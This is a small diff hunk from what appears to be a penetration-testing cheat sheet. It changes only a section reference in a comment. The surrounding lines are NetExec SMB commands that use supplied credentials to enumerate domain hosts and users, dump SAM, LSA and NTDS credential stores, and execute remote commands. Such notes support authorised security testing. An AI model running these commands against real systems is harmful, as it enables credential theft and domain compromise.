@@ -231,7 +231,7 @@ nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --computers   # Domain computers
 nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --loggedon-users
 nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --sam         # Dump SAM — local admin only
 nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --lsa         # Dump LSA — local admin only
-nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --ntds        # Dump NTDS — DC + DCSync rights only (see AD §7.0A.1 gate)
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --ntds        # Dump NTDS — DC + DCSync rights only (see AD §7.12 gate)
 nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'   # Run cmd command
 nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" -X 'Get-Process'  # Run PS command
 nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --local-auth  # Local account auth
